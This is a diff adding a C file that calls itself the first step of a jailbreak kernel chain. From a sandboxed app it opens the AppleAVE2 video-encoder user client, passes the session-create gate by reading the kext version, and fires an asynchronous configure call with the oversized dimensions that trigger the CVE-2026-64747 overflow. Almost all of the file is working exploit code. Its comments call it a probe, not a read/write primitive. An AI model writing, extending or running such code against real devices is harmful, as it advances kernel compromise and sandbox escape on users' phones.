@@ -1,0 +1,209 @@
+// jb_ave2.c — AppleAVE2 reachability probe (CVE-2026-64747 family).
+//
+// This is the FIRST real step of the kernel chain, not the primitive. It
+// answers one question on the actual device:
+//
+//   can a sandboxed, sideloaded app on 26.1 reach AppleAVE2UserClient,
+//   open it, create an encoder session, and drive the configure gate?
+//
+// The wire format is the public RE of CVE-2026-64747
+// (eddinos2/CVE-2026-64747, out/cve/64747_ave2_wire.h):
+//   sel1 CREATE     in 0x920  out 0x28
+//   sel4 CONFIGURE  in 0x1a0a0 out 0x20, ASYNC ONLY
+//                   (kernel gate IO_Config:337 rejects the sync path
+//                    before any validation).
+//
+// The overflow dimensions (64656x8080, HEVC 10-bit multipass) are fired
+// ONLY after sel1 returned a non-zero session cookie. Without a session
+// the configure gate cannot be reached, so this probe never fires the
+// overflow blindly on launch. If create fails (wrong kext version string
+// on a given build, sandbox denial, missing session params) the probe
+// stops at that gate and reports the exact kernel return code.
+//
+// Nothing here is a kread/kwrite primitive. jb_uaf_open() logs the
+// result and still refuses: a reached user client is a door, not a key.
+#include <stdint.h>
+#include <stddef.h>
+#include <string.h>
+#include <stdlib.h>
+#include <mach/mach.h>
+#include <mach/mach_time.h>
+#include <IOKit/IOKitLib.h>
+#include <CoreFoundation/CoreFoundation.h>
+#include "jb_proto.h"
+
+#define AVE2_SEL_CREATE     1u
+#define AVE2_SEL_CONFIGURE  4u
+
+#define AVE2_CREATE_IN      0x920u
+#define AVE2_CREATE_OUT     0x28u
+#define AVE2_CONF_IN        0x1a0a0u
+#define AVE2_CONF_OUT       0x20u
+
+// create-struct fields (64747_ave2_wire.h)
+#define AVE2_C_OFF_VERSION  0x28u    // char[15], must equal kext version
+#define AVE2_C_OFF_LOGIDX   0x808u   // u64, must exceed kernel counter
+#define AVE2_C_OFF_LOGLEVEL 0x910u   // s32 >= 1
+#define AVE2_C_OFF_LOGCOUNT 0x914u   // s32 > 0
+#define AVE2_C_OFF_ENCTYPE  0x918u   // s32 >= 1
+
+// configure-struct absolute offsets (64747_ave2_wire.h)
+#define AVE2_F_WIDTH        0xd90u
+#define AVE2_F_HEIGHT       0xd94u
+#define AVE2_F_ENCTYPE      0x3204u
+#define AVE2_F_SLICES       0x2ffcu
+#define AVE2_F_NUMVIEWS     0x3130u
+#define AVE2_F_NUMLAYERS    0x312cu
+#define AVE2_F_P6           0x2f64u  // chroma; 2 = 4:2:0
+#define AVE2_F_P8           0x2f68u  // bit depth; 10
+#define AVE2_F_P9           0x2f74u  // byte; bit0 must be 0
+
+static int ave2_key(io_registry_entry_t e, const char *key,
+                    char *out, size_t cap)
+{
+    CFStringRef k = CFStringCreateWithCString(kCFAllocatorDefault, key,
+                                              kCFStringEncodingUTF8);
+    if (!k) return -1;
+    CFTypeRef v = IORegistryEntryCreateCFProperty(e, k, kCFAllocatorDefault, 0);
+    CFRelease(k);
+    if (!v) return -1;
+    int rc = -1;
+    if (CFGetTypeID(v) == CFStringGetTypeID() &&
+        CFStringGetCString((CFStringRef)v, out, (CFIndex)cap,
+                           kCFStringEncodingUTF8))
+        rc = 0;
+    CFRelease(v);
+    return rc;
+}
+
+// The create gate compares in+0x28 against the KEXT's own version string.
+// We do not hard-code it: read it from the IORegistry, walking up a few
+// parents because the version usually hangs off the provider, not the
+// service node itself.
+static int ave2_read_version(io_service_t svc, char *out, size_t cap)
+{
+    static const char *keys[] = {
+        "CFBundleVersion", "CFBundleShortVersionString", "Version"
+    };
+    io_registry_entry_t cur = svc;
+    int owned = 0;
+
+    for (int depth = 0; depth < 4; depth++) {
+        for (unsigned i = 0; i < sizeof(keys) / sizeof(keys[0]); i++) {
+            if (ave2_key(cur, keys[i], out, cap) == 0) {
+                if (owned) IOObjectRelease(cur);
+                return 0;
+            }
+        }
+        io_registry_entry_t parent = 0;
+        if (IORegistryEntryGetParentEntry(cur, kIOServicePlane, &parent)
+                != KERN_SUCCESS || !parent)
+            break;
+        if (owned) IOObjectRelease(cur);
+        cur = parent;
+        owned = 1;
+    }
+    if (owned) IOObjectRelease(cur);
+    return -1;
+}
+
+// CREATE (sel1) then, only on a real session cookie, CONFIGURE (sel4).
+static void ave2_session(io_connect_t conn, struct jb_ave2_info *info)
+{
+    uint8_t *cin = calloc(1, AVE2_CREATE_IN);
+    if (!cin) return;
+    uint8_t cout[AVE2_CREATE_OUT];
+    memset(cout, 0, sizeof cout);
+
+    if (info->version[0])
+        memcpy(cin + AVE2_C_OFF_VERSION, info->version, 15);
+    *(uint32_t *)(void *)(cin + AVE2_C_OFF_LOGLEVEL) = 1;
+    *(uint32_t *)(void *)(cin + AVE2_C_OFF_LOGCOUNT) = 1;
+    *(uint32_t *)(void *)(cin + AVE2_C_OFF_ENCTYPE)  = 1;
+    *(uint64_t *)(void *)(cin + AVE2_C_OFF_LOGIDX)   = mach_absolute_time();
+
+    size_t osz = sizeof cout;
+    kern_return_t kr = IOConnectCallStructMethod(conn, AVE2_SEL_CREATE,
+                                                 cin, AVE2_CREATE_IN,
+                                                 cout, &osz);
+    info->create_kr = (uint32_t)kr;
+    if (osz >= 0x20) {
+        memcpy(&info->session, cout + 0x00, sizeof info->session);
+        memcpy(&info->create_status, cout + 0x18, sizeof info->create_status);
+    }
+    free(cin);
+
+    // No session => the configure gate is unreachable. Do not poke it.
+    if (kr != KERN_SUCCESS || !info->session)
+        return;
+
+    uint8_t *in = calloc(1, AVE2_CONF_IN);
+    if (!in) return;
+    uint8_t out[AVE2_CONF_OUT];
+    memset(out, 0, sizeof out);
+
+    // header: dataCnt/mode0/mode1 stay 0 (signed, ">= 0" gate passes)
+    *(int32_t *)(void *)(in + AVE2_F_WIDTH)    = 64656;
+    *(int32_t *)(void *)(in + AVE2_F_HEIGHT)   = 8080;
+    *(int32_t *)(void *)(in + AVE2_F_ENCTYPE)  = 1;   // must equal session
+    *(uint32_t *)(void *)(in + AVE2_F_SLICES)  = 1;
+    *(uint32_t *)(void *)(in + AVE2_F_NUMVIEWS)= 1;
+    *(uint32_t *)(void *)(in + AVE2_F_NUMLAYERS)= 1;
+    *(uint32_t *)(void *)(in + AVE2_F_P6)      = 2;   // chroma 4:2:0
+    *(uint32_t *)(void *)(in + AVE2_F_P8)      = 10;  // 10-bit
+    in[AVE2_F_P9] = 0;                                // p9 bit0 = 0
+
+    mach_port_t wake = MACH_PORT_NULL;
+    if (mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE,
+                           &wake) != KERN_SUCCESS) {
+        free(in);
+        return;
+    }
+    uint64_t ref = 0;
+    size_t cosz = sizeof out;
+    kr = IOConnectCallAsyncStructMethod(conn, AVE2_SEL_CONFIGURE,
+                                        wake, &ref, 1,
+                                        in, AVE2_CONF_IN, out, &cosz);
+    info->configure_kr = (uint32_t)kr;
+    if (cosz >= 0x1c)
+        memcpy(&info->configure_status, out + 0x18,
+               sizeof info->configure_status);
+    mach_port_mod_refs(mach_task_self(), wake, MACH_PORT_RIGHT_RECEIVE, -1);
+    free(in);
+}
+
+int jb_ave2_probe(struct jb_ave2_info *info)
+{
+    if (!info) return -1;
+    memset(info, 0, sizeof *info);
+
+    CFMutableDictionaryRef match = IOServiceMatching("AppleAVE2Driver");
+    if (!match) return -2;
+    io_service_t svc = IOServiceGetMatchingService(kIOMasterPortDefault, match);
+    if (!svc) return -3;
+    info->service_found = 1;
+    (void)ave2_read_version(svc, info->version, sizeof info->version);
+
+    io_connect_t conn = 0;
+    kern_return_t kr = IOServiceOpen(svc, mach_task_self(), 1, &conn);
+    info->open_type1_kr = (uint32_t)kr;
+    if (kr == KERN_SUCCESS && conn) {
+        info->conn = (uint32_t)conn;
+        ave2_session(conn, info);
+        IOServiceClose(conn);
+        IOObjectRelease(svc);
+        return 0;
+    }
+
+    // Fallback: some builds only expose the type-0 client.
+    io_connect_t c0 = 0;
+    kr = IOServiceOpen(svc, mach_task_self(), 0, &c0);
+    info->open_type0_kr = (uint32_t)kr;
+    if (kr == KERN_SUCCESS && c0) {
+        info->conn = (uint32_t)c0;
+        ave2_session(c0, info);
+        IOServiceClose(c0);
+    }
+    IOObjectRelease(svc);
+    return 0;
+}
